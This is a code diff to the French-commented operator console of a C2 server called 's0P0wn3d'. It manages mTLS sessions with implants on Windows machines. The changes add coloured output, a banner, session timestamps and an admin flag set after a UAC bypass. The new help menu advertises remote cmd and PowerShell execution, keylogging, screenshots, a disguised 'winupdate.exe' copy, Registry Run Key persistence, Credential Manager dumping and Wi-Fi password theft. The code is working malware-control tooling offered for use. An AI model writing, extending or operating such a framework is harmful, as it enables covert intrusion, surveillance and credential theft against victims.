@@ -46,10 +46,21 @@
 #include <string.h>
 #include <unistd.h>
 #include <pthread.h>
+#include <time.h>
 
 #define BUFFER_SIZE   4096     /* taille max d'une réponse de l'implant   */
 #define MAX_CMD_LEN   1024     /* taille max d'une commande opérateur     */
 #define MAX_SESSIONS  32       /* nombre max de sessions simultanées      */
+
+/* ========================= Couleurs ANSI ========================= */
+
+#define C_RESET   "\033[0m"
+#define C_RED     "\033[1;31m"
+#define C_GREEN   "\033[1;32m"
+#define C_YELLOW  "\033[1;33m"
+#define C_CYAN    "\033[1;36m"
+#define C_WHITE   "\033[1;37m"
+#define C_DIM     "\033[2m"
 
 /* ========================= Gestion des sessions ========================= */
 
@@ -58,6 +69,8 @@ typedef struct {
     tls_conn    *conn;         /* connexion TLS vers l'implant            */
     char         info[128];    /* description affichée dans 'sessions'    */
     int          alive;        /* 1 = active, 0 = déconnectée/fermée     */
+    int          elevated;     /* 1 = session admin (post-UAC bypass)     */
+    time_t       connected_at; /* timestamp de connexion                  */
     pthread_t    tid;          /* réservé pour usage futur                */
 } session_t;
 
@@ -79,14 +92,36 @@ static int add_session(tls_conn *c) {
         return -1;
     }
     int id = g_session_count;
-    g_sessions[id].id    = id;
-    g_sessions[id].conn  = c;
-    g_sessions[id].alive = 1;
+    g_sessions[id].id           = id;
+    g_sessions[id].conn         = c;
+    g_sessions[id].alive        = 1;
+    g_sessions[id].elevated     = 0;
+    g_sessions[id].connected_at = time(NULL);
     snprintf(g_sessions[id].info, sizeof(g_sessions[id].info),
              "Implant #%d (%s)", id, tls_version(c));
     g_session_count++;
     pthread_mutex_unlock(&g_lock);
     return id;
+}
+
+/* ========================= Bannière ========================= */
+
+static void print_banner(const char *ip, int port) {
+    printf("\n");
+    printf(C_RED
+        "  ╔═══════════════════════════════════════════════╗\n"
+        "  ║                                               ║\n"
+        "  ║           s0P0wn3d  —  C2 Server              ║\n"
+        "  ║         Command & Control Framework            ║\n"
+        "  ║                                               ║\n"
+        "  ╚═══════════════════════════════════════════════╝\n"
+        C_RESET "\n");
+    printf(C_DIM "  ───────────────────────────────────────────────\n" C_RESET);
+    printf("  " C_CYAN "Protocole" C_RESET "   mTLS 1.3 (certificats mutuels)\n");
+    printf("  " C_CYAN "Ecoute" C_RESET "      %s:%d\n", ip, port);
+    printf("  " C_CYAN "Sessions" C_RESET "    max %d\n", MAX_SESSIONS);
+    printf(C_DIM "  ───────────────────────────────────────────────\n" C_RESET);
+    printf("\n");
 }
 
 /* ========================= Thread d'écoute ========================= */
@@ -105,13 +140,13 @@ static void *accept_thread(void *arg) {
 
         int id = add_session(c);
         if (id < 0) {
-            fprintf(stderr, "[C2] Max sessions atteint, connexion refusée\n");
+            fprintf(stderr, C_RED "[!] Max sessions atteint, connexion refusée" C_RESET "\n");
             tls_close(c);
             continue;
         }
         /* Notification dans le terminal (peut interrompre l'affichage du prompt) */
-        printf("\n[+] Nouvelle session #%d (%s)\n", id, tls_version(c));
-        printf("[C2]> ");
+        printf("\n" C_GREEN "[+] Nouvelle session #%d" C_RESET " (%s)\n", id, tls_version(c));
+        printf(C_CYAN "[C2]> " C_RESET);
         fflush(stdout);
     }
     return NULL;
@@ -140,11 +175,18 @@ static void interact(session_t *s) {
     char buf[BUFFER_SIZE];
     int  n;
 
-    printf("[*] Session #%d — %s\n", s->id, s->info);
-    printf("[*] 'elevate' = admin | 'bg' = menu | 'close' = fermer session | 'exit' = quitter implant\n\n");
+    printf("\n" C_GREEN "[+] Session #%d" C_RESET " — %s", s->id, s->info);
+    if (s->elevated)
+        printf(" [" C_RED "admin" C_RESET "]");
+    else
+        printf(" [user]");
+    printf("\n" C_DIM "    Tapez 'help' pour la liste des commandes" C_RESET "\n\n");
 
     for (;;) {
-        printf("[S%d]> ", s->id);
+        if (s->elevated)
+            printf(C_RED "[S%d|admin]> " C_RESET, s->id);
+        else
+            printf(C_CYAN "[S%d|user]> " C_RESET, s->id);
         fflush(stdout);
 
         if (fgets(cmd, sizeof(cmd), stdin) == NULL)
@@ -163,11 +205,42 @@ static void interact(session_t *s) {
         if (strcmp(cmd, "background") == 0 || strcmp(cmd, "bg") == 0)
             break;
 
+        /* help : affiche toutes les commandes disponibles */
+        if (strcmp(cmd, "help") == 0) {
+            printf("\n");
+            printf(C_YELLOW "  --- Commandes C2 (locales) ---" C_RESET "\n");
+            printf("  " C_WHITE "bg / background" C_RESET "       retour au menu principal\n");
+            printf("  " C_WHITE "close" C_RESET "                 fermer la session (kill implant)\n");
+            printf("  " C_WHITE "help" C_RESET "                  cette aide\n");
+            printf("\n");
+            printf(C_YELLOW "  --- Commandes implant ---" C_RESET "\n");
+            printf("  " C_WHITE "<commande>" C_RESET "            execution via cmd.exe\n");
+            printf("  " C_WHITE "ps <commande>" C_RESET "         execution via PowerShell\n");
+            printf("  " C_WHITE "sh <commande>" C_RESET "         shell built-in natif (ls, cd, pwd, cat, whoami, sysinfo, ps, netstat, help)\n");
+            printf("  " C_WHITE "elevate" C_RESET "               UAC bypass auto — lance une session admin\n");
+            printf("  " C_WHITE "privesc <exe_path>" C_RESET "    UAC bypass manuel — lance un exe en admin\n");
+            printf("  " C_WHITE "keylog_start" C_RESET "          demarrer le keylogger\n");
+            printf("  " C_WHITE "keylog_stop" C_RESET "           arreter le keylogger\n");
+            printf("  " C_WHITE "keylog_dump" C_RESET "           recuperer les frappes capturees\n");
+            printf("  " C_WHITE "screenshot [path]" C_RESET "     capture d'ecran PNG sur la cible\n");
+            printf("  " C_WHITE "masquerade_install" C_RESET "    copie vers %%APPDATA%%\\winupdate.exe\n");
+            printf("  " C_WHITE "masquerade_remove" C_RESET "     supprime la copie masquee\n");
+            printf("  " C_WHITE "masquerade_status" C_RESET "     etat de la copie masquee\n");
+            printf("  " C_WHITE "persist_install" C_RESET "       installe la persistance (Registry Run Key)\n");
+            printf("  " C_WHITE "persist_remove" C_RESET "        supprime la persistance\n");
+            printf("  " C_WHITE "persist_status" C_RESET "        verifie si la persistance est active\n");
+            printf("  " C_WHITE "loot_creds" C_RESET "            dump Windows Credential Manager\n");
+            printf("  " C_WHITE "loot_wifi" C_RESET "             extraction mots de passe Wi-Fi\n");
+            printf("  " C_WHITE "exit" C_RESET "                  arret definitif de l'implant\n");
+            printf("\n");
+            continue;
+        }
+
         /* close : envoie 'exit' à l'implant pour le tuer, puis retour menu */
         if (strcmp(cmd, "close") == 0) {
             tls_send(s->conn, "exit", 4);
             tls_recv(s->conn, buf, sizeof(buf) - 1); /* ack "BYE" */
-            printf("[*] Session #%d fermée\n", s->id);
+            printf(C_YELLOW "[*] Session #%d fermée" C_RESET "\n", s->id);
             tls_close(s->conn);
             s->conn  = NULL;
             s->alive = 0;
@@ -175,7 +248,7 @@ static void interact(session_t *s) {
         }
 
         if (!s->alive) {
-            printf("[!] Session morte\n");
+            printf(C_RED "[!] Session morte" C_RESET "\n");
             break;
         }
 
@@ -196,7 +269,7 @@ static void interact(session_t *s) {
 
             /* Envoie la commande à l'implant */
             if (tls_send(s->conn, "elevate", 7) <= 0) {
-                fprintf(stderr, "[C2] Envoi échoué\n");
+                printf(C_RED "[!] Envoi échoué — connexion perdue" C_RESET "\n");
                 s->alive = 0;
                 break;
             }
@@ -212,7 +285,7 @@ static void interact(session_t *s) {
             }
 
             /* Attend que l'implant élevé se connecte (max 10 secondes) */
-            printf("\n[*] Attente de la session élevée…\n");
+            printf("\n" C_YELLOW "[*] Attente de la session élevée…" C_RESET "\n");
             fflush(stdout);
             for (int w = 0; w < 20; w++) {
                 usleep(500000); /* 500ms par itération, 20 × 500ms = 10s max */
@@ -222,10 +295,11 @@ static void interact(session_t *s) {
             /* Si une nouvelle session est apparue, on switch dessus */
             if (g_session_count > before) {
                 int new_id = g_session_count - 1;
-                printf("[+] Session élevée #%d connectée !\n\n", new_id);
+                g_sessions[new_id].elevated = 1;
+                printf(C_GREEN "[+] Session élevée #%d connectée !" C_RESET "\n", new_id);
                 interact(&g_sessions[new_id]); /* appel récursif */
             } else {
-                printf("[!] Timeout — aucune nouvelle session détectée\n");
+                printf(C_RED "[!] Timeout — aucune nouvelle session détectée" C_RESET "\n");
             }
             continue;
         }
@@ -233,7 +307,10 @@ static void interact(session_t *s) {
         /* --- Commandes envoyées à l'implant --- */
 
         if (tls_send(s->conn, cmd, (int)len) <= 0) {
-            fprintf(stderr, "[C2] Envoi échoué — session fermée\n");
+            printf("\n");
+            printf(C_RED "  ╔══════════════════════════════════════════╗\n");
+            printf(      "  ║  Connexion perdue — session #%-3d         ║\n", s->id);
+            printf(      "  ╚══════════════════════════════════════════╝" C_RESET "\n\n");
             s->alive = 0;
             break;
         }
@@ -241,7 +318,7 @@ static void interact(session_t *s) {
         /* exit : l'implant s'arrête complètement (pas juste la session) */
         if (strcmp(cmd, "exit") == 0) {
             tls_recv(s->conn, buf, sizeof(buf) - 1); /* ack "BYE" */
-            printf("[*] Session #%d fermée\n", s->id);
+            printf(C_YELLOW "[*] Session #%d fermée" C_RESET "\n", s->id);
             tls_close(s->conn);
             s->conn  = NULL;
             s->alive = 0;
@@ -264,7 +341,10 @@ static void interact(session_t *s) {
                 break;
         }
         if (n <= 0) {
-            fprintf(stderr, "[C2] Implant #%d déconnecté\n", s->id);
+            printf("\n");
+            printf(C_RED "  ╔══════════════════════════════════════════╗\n");
+            printf(      "  ║  Connexion perdue — session #%-3d         ║\n", s->id);
+            printf(      "  ╚══════════════════════════════════════════╝" C_RESET "\n\n");
             s->alive = 0;
             break;
         }
@@ -285,17 +365,16 @@ int main(int argc, char *argv[]) {
 
     /* Initialisation réseau (WSAStartup sur Windows, no-op sur Linux) */
     if (tls_init() != 0) {
-        fprintf(stderr, "[C2] Init réseau impossible\n");
+        fprintf(stderr, C_RED "[!] Init réseau impossible" C_RESET "\n");
         return 1;
     }
 
-    printf("[*] C2 Server — TLS/mTLS (multi-client)\n");
-    fflush(stdout);
+    print_banner(ip, cfg_port());
 
     /* Crée le socket d'écoute TCP (bind + listen) */
     g_listener_fd = tls_listen(ip, cfg_port());
     if (g_listener_fd < 0) {
-        fprintf(stderr, "[C2] Impossible d'écouter sur %s:%d\n", ip, cfg_port());
+        fprintf(stderr, C_RED "[!] Impossible d'écouter sur %s:%d" C_RESET "\n", ip, cfg_port());
         return 1;
     }
 
@@ -306,21 +385,21 @@ int main(int argc, char *argv[]) {
 
     /* Attend la première connexion d'un implant avant d'afficher le prompt.
      * Polling toutes les 200ms sur g_session_count (modifié par accept_thread). */
-    printf("[*] En attente de connexion…\n");
+    printf(C_YELLOW "[*] En attente de connexion…" C_RESET "\n");
     fflush(stdout);
 
     while (g_session_count == 0)
         usleep(200000);
 
     /* Auto-entre dans la première session (pas besoin de 'use 0') */
-    printf("[+] Implant connecté — session #0\n\n");
+    printf(C_GREEN "[+] Implant connecté — session #0" C_RESET "\n");
     interact(&g_sessions[0]);
 
     /* --- Menu principal --- */
     /* On arrive ici quand l'opérateur fait 'bg' depuis une session,
      * ou quand une session se ferme (close/exit/déconnexion). */
     for (;;) {
-        printf("[C2]> ");
+        printf(C_CYAN "[C2]> " C_RESET);
         fflush(stdout);
 
         if (fgets(cmd, sizeof(cmd), stdin) == NULL)
@@ -335,15 +414,27 @@ int main(int argc, char *argv[]) {
         /* sessions : affiche le tableau de toutes les sessions */
         if (strcmp(cmd, "sessions") == 0 || strcmp(cmd, "list") == 0) {
             pthread_mutex_lock(&g_lock);
-            printf("\n  ID   État     Info\n");
-            printf("  ---  -------  ----\n");
+            printf("\n");
+            printf(C_DIM "  %-4s  %-8s  %-10s  %-7s  %s" C_RESET "\n",
+                   "ID", "Etat", "Connecte", "Niveau", "Info");
+            printf(C_DIM "  ----  --------  ----------  -------  --------------------" C_RESET "\n");
             for (int i = 0; i < g_session_count; i++) {
-                printf("  %-3d  %-7s  %s\n", i,
-                       g_sessions[i].alive ? "active" : "morte",
-                       g_sessions[i].info);
+                char timebuf[16];
+                struct tm *tm_info = localtime(&g_sessions[i].connected_at);
+                strftime(timebuf, sizeof(timebuf), "%H:%M:%S", tm_info);
+
+                const char *state_color = g_sessions[i].alive ? C_GREEN : C_RED;
+                const char *state_text  = g_sessions[i].alive ? "active" : "morte";
+
+                printf("  %-4d  %s%-8s" C_RESET "  %-10s  ", i, state_color, state_text, timebuf);
+                if (g_sessions[i].elevated)
+                    printf(C_RED "admin  " C_RESET " ");
+                else
+                    printf("user    ");
+                printf("%s\n", g_sessions[i].info);
             }
             if (g_session_count == 0)
-                printf("  (aucune session)\n");
+                printf("  " C_DIM "(aucune session)" C_RESET "\n");
             printf("\n");
             pthread_mutex_unlock(&g_lock);
             continue;
@@ -354,12 +445,12 @@ int main(int argc, char *argv[]) {
             int id = atoi(cmd + 4);
             pthread_mutex_lock(&g_lock);
             if (id < 0 || id >= g_session_count) {
-                printf("[!] Session #%d invalide\n", id);
+                printf(C_RED "[!] Session #%d invalide" C_RESET "\n", id);
                 pthread_mutex_unlock(&g_lock);
                 continue;
             }
             if (!g_sessions[id].alive) {
-                printf("[!] Session #%d morte\n", id);
+                printf(C_RED "[!] Session #%d morte" C_RESET "\n", id);
                 pthread_mutex_unlock(&g_lock);
                 continue;
             }
@@ -371,7 +462,7 @@ int main(int argc, char *argv[]) {
 
         /* exit/quit : ferme proprement toutes les sessions et quitte */
         if (strcmp(cmd, "exit") == 0 || strcmp(cmd, "quit") == 0) {
-            printf("[*] Fermeture du C2…\n");
+            printf(C_YELLOW "[*] Fermeture du C2…" C_RESET "\n");
             pthread_mutex_lock(&g_lock);
             for (int i = 0; i < g_session_count; i++) {
                 if (g_sessions[i].alive && g_sessions[i].conn) {
@@ -386,13 +477,17 @@ int main(int argc, char *argv[]) {
         }
 
         if (strcmp(cmd, "help") == 0) {
-            printf("\n  sessions / list   — lister les sessions\n");
-            printf("  use <id>          — interagir avec une session\n");
-            printf("  exit / quit       — quitter le C2\n\n");
+            printf("\n");
+            printf(C_YELLOW "  --- Menu principal ---" C_RESET "\n");
+            printf("  " C_WHITE "sessions / list" C_RESET "   lister les sessions\n");
+            printf("  " C_WHITE "use <id>" C_RESET "          interagir avec une session\n");
+            printf("  " C_WHITE "exit / quit" C_RESET "       quitter le C2\n");
+            printf("  " C_WHITE "help" C_RESET "              cette aide\n");
+            printf("\n");
             continue;
         }
 
-        printf("[!] Commande inconnue. Tapez 'help'\n");
+        printf(C_RED "[!] Commande inconnue." C_RESET " Tapez " C_WHITE "help" C_RESET "\n");
     }
 
     tls_cleanup();
